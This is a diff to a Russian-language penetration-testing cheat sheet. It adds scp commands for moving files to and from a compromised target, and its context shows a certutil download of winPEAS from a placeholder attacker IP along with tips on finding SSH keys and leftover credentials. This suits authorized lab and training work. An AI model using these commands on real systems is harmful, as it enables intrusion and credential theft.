@@ -76,6 +76,14 @@ chmod +x linpeas.sh
 certutil -urlcache -split -f http://<attacker-ip>:8000/winPEASx64.exe C:\Users\Public\winPEASx64.exe
 ```
 
+## Передача файлов по SSH (если есть валидные креды/ключ)
+```bash
+scp <user>@<target>:/home/<user>/book.txt ./     # скачать файл с цели
+scp ./linpeas.sh <user>@<target>:/tmp/           # закачать файл на цель
+```
+Удобно, когда на цели уже есть SSH-доступ — не нужно поднимать отдельный
+HTTP-сервер, как для `wget`/`certutil`.
+
 ## Поиск учётки/доступа после первого шелла
 - `/home/<user>/.ssh` — чужие SSH-ключи часто дают прямой доступ.
 - Креды, оставленные в файлах/истории команд (см.
